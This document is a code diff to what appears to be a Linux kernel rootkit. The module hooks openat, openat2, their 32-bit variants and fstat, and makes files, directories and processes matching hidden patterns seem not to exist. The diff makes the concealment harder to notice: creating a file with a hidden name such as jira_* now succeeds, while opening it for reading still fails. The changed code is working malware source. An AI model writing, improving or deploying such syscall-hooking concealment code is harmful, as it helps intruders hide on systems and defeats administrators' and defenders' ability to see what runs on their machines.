@@ -64,10 +64,18 @@ static notrace bool is_hidden_proc_path(const char __user *pathname)
     return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid);
 }
 
+/* Don't block O_CREAT: a user creating a file whose name happens to match
+ * a hidden pattern must succeed (otherwise touch/mkdir fail on jira_* etc.).
+ * The subsequent read side is still blocked because reads use O_RDONLY. */
+#ifndef O_CREAT
+#define O_CREAT 0x40
+#endif
+
 static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->si;
-    if (should_hide_path(pathname))
+    int flags = (int)regs->dx;
+    if (!(flags & O_CREAT) && should_hide_path(pathname))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -110,7 +118,8 @@ static notrace asmlinkage long hook_faccessat2(const struct pt_regs *regs)
 static notrace asmlinkage long hook_openat32(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->cx;
-    if (should_hide_path(pathname))
+    int flags = (int)regs->dx;
+    if (!(flags & O_CREAT) && should_hide_path(pathname))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -121,7 +130,8 @@ static notrace asmlinkage long hook_openat32(const struct pt_regs *regs)
 static notrace asmlinkage long hook_openat32_compat(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->cx;
-    if (should_hide_path(pathname))
+    int flags = (int)regs->dx;
+    if (!(flags & O_CREAT) && should_hide_path(pathname))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -156,7 +166,11 @@ static notrace asmlinkage long hook_faccessat32(const struct pt_regs *regs)
 static notrace asmlinkage long hook_openat2(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->si;
-    if (should_hide_path(pathname))
+    const void __user *how = (const void __user *)regs->dx;
+    __u64 flags = 0;
+    if (how && copy_from_user(&flags, how, sizeof(flags)) != 0)
+        flags = 0;
+    if (!(flags & O_CREAT) && should_hide_path(pathname))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -183,8 +197,8 @@ static notrace asmlinkage long hook_fstat(const struct pt_regs *regs)
     }
     if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
         const char *name = fp->f_path.dentry->d_name.name;
-        for (i = 0; hidden_patterns[i]; i++) {
-            if (ci_contains(name, hidden_patterns[i])) {
+        for (i = 0; nch_patterns[i]; i++) {
+            if (ci_contains(name, nch_patterns[i])) {
                 fdput(f);
                 return -EBADF;
             }
@@ -214,8 +228,8 @@ static notrace asmlinkage long hook_fstat32(const struct pt_regs *regs)
     }
     if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
         const char *name = fp->f_path.dentry->d_name.name;
-        for (i = 0; hidden_patterns[i]; i++) {
-            if (ci_contains(name, hidden_patterns[i])) {
+        for (i = 0; nch_patterns[i]; i++) {
+            if (ci_contains(name, nch_patterns[i])) {
                 fdput(f);
                 return -EBADF;
             }
